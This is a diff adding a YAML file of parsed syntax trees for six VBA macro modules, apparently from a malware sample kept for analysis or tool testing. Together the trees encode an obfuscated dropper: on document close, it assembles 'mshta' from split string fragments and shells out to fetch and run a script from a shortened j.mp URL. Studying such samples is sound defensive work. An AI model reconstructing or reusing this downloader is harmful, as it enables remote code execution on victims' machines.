@@ -1,0 +1,351 @@
+case: ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021
+modules:
+- path: scripts/ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021/Morgan.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Morgan"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 4
+        name: Auto_close
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 3
+          kind:
+            type: call
+            callee:
+              source: klijk
+              kind:
+                type: identifier
+                name: klijk
+            args: []
+            explicit_call: false
+    diagnostics: []
+  expressions:
+  - line: 3
+    context: call.callee
+    expression:
+      source: klijk
+      kind:
+        type: identifier
+        name: klijk
+- path: scripts/ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021/gorcia1.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"gorcia1"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 6
+        name: opopo
+        kind: function
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 4
+          kind:
+            type: assignment
+            target:
+              source: opopo
+              kind:
+                type: identifier
+                name: opopo
+            value:
+              source: '"m"'
+              kind:
+                type: literal
+                literal: string
+                value: m
+            set: false
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 4
+    context: assignment.target
+    expression:
+      source: opopo
+      kind:
+        type: identifier
+        name: opopo
+  - line: 4
+    context: assignment.value
+    expression:
+      source: '"m"'
+      kind:
+        type: literal
+        literal: string
+        value: m
+- path: scripts/ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021/gorcia2.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"gorcia2"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 5
+        name: klijk
+        kind: function
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 4
+          kind:
+            type: call
+            callee:
+              source: Shell
+              kind:
+                type: identifier
+                name: Shell
+            args:
+            - source: kokoko
+              kind:
+                type: identifier
+                name: kokoko
+            explicit_call: false
+    diagnostics: []
+  expressions:
+  - line: 4
+    context: call.callee
+    expression:
+      source: Shell
+      kind:
+        type: identifier
+        name: Shell
+  - line: 4
+    context: call.arg
+    expression:
+      source: kokoko
+      kind:
+        type: identifier
+        name: kokoko
+- path: scripts/ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021/gorcia3.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"gorcia3"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 5
+        name: kokoko
+        kind: function
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 4
+          kind:
+            type: assignment
+            target:
+              source: kokoko
+              kind:
+                type: identifier
+                name: kokoko
+            value:
+              source: opopo + mksmdas + jdsakdaw + "ta http://%20%20@j.mp/asdakdxassddodkasodkaos"
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: opopo + mksmdas + jdsakdaw
+                  kind:
+                    type: binary
+                    operator: +
+                    left:
+                      source: opopo + mksmdas
+                      kind:
+                        type: binary
+                        operator: +
+                        left:
+                          source: opopo
+                          kind:
+                            type: identifier
+                            name: opopo
+                        right:
+                          source: mksmdas
+                          kind:
+                            type: identifier
+                            name: mksmdas
+                    right:
+                      source: jdsakdaw
+                      kind:
+                        type: identifier
+                        name: jdsakdaw
+                right:
+                  source: '"ta http://%20%20@j.mp/asdakdxassddodkasodkaos"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ta http://%20%20@j.mp/asdakdxassddodkasodkaos
+            set: false
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 4
+    context: assignment.target
+    expression:
+      source: kokoko
+      kind:
+        type: identifier
+        name: kokoko
+  - line: 4
+    context: assignment.value
+    expression:
+      source: opopo + mksmdas + jdsakdaw + "ta http://%20%20@j.mp/asdakdxassddodkasodkaos"
+      kind:
+        type: binary
+        operator: +
+        left:
+          source: opopo + mksmdas + jdsakdaw
+          kind:
+            type: binary
+            operator: +
+            left:
+              source: opopo + mksmdas
+              kind:
+                type: binary
+                operator: +
+                left:
+                  source: opopo
+                  kind:
+                    type: identifier
+                    name: opopo
+                right:
+                  source: mksmdas
+                  kind:
+                    type: identifier
+                    name: mksmdas
+            right:
+              source: jdsakdaw
+              kind:
+                type: identifier
+                name: jdsakdaw
+        right:
+          source: '"ta http://%20%20@j.mp/asdakdxassddodkasodkaos"'
+          kind:
+            type: literal
+            literal: string
+            value: ta http://%20%20@j.mp/asdakdxassddodkasodkaos
+- path: scripts/ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021/gorcia4.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"gorcia4"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 6
+        name: mksmdas
+        kind: function
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 4
+          kind:
+            type: assignment
+            target:
+              source: mksmdas
+              kind:
+                type: identifier
+                name: mksmdas
+            value:
+              source: '"s"'
+              kind:
+                type: literal
+                literal: string
+                value: s
+            set: false
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 4
+    context: assignment.target
+    expression:
+      source: mksmdas
+      kind:
+        type: identifier
+        name: mksmdas
+  - line: 4
+    context: assignment.value
+    expression:
+      source: '"s"'
+      kind:
+        type: literal
+        literal: string
+        value: s
+- path: scripts/ba5c251f78a1d57b72901f4ff80824d6ad0aa4bf1931c593a36254db4ab41021/gorcia5.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"gorcia5"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 6
+        name: jdsakdaw
+        kind: function
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 4
+          kind:
+            type: assignment
+            target:
+              source: jdsakdaw
+              kind:
+                type: identifier
+                name: jdsakdaw
+            value:
+              source: '"h"'
+              kind:
+                type: literal
+                literal: string
+                value: h
+            set: false
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 4
+    context: assignment.target
+    expression:
+      source: jdsakdaw
+      kind:
+        type: identifier
+        name: jdsakdaw
+  - line: 4
+    context: assignment.value
+    expression:
+      source: '"h"'
+      kind:
+        type: literal
+        literal: string
+        value: h
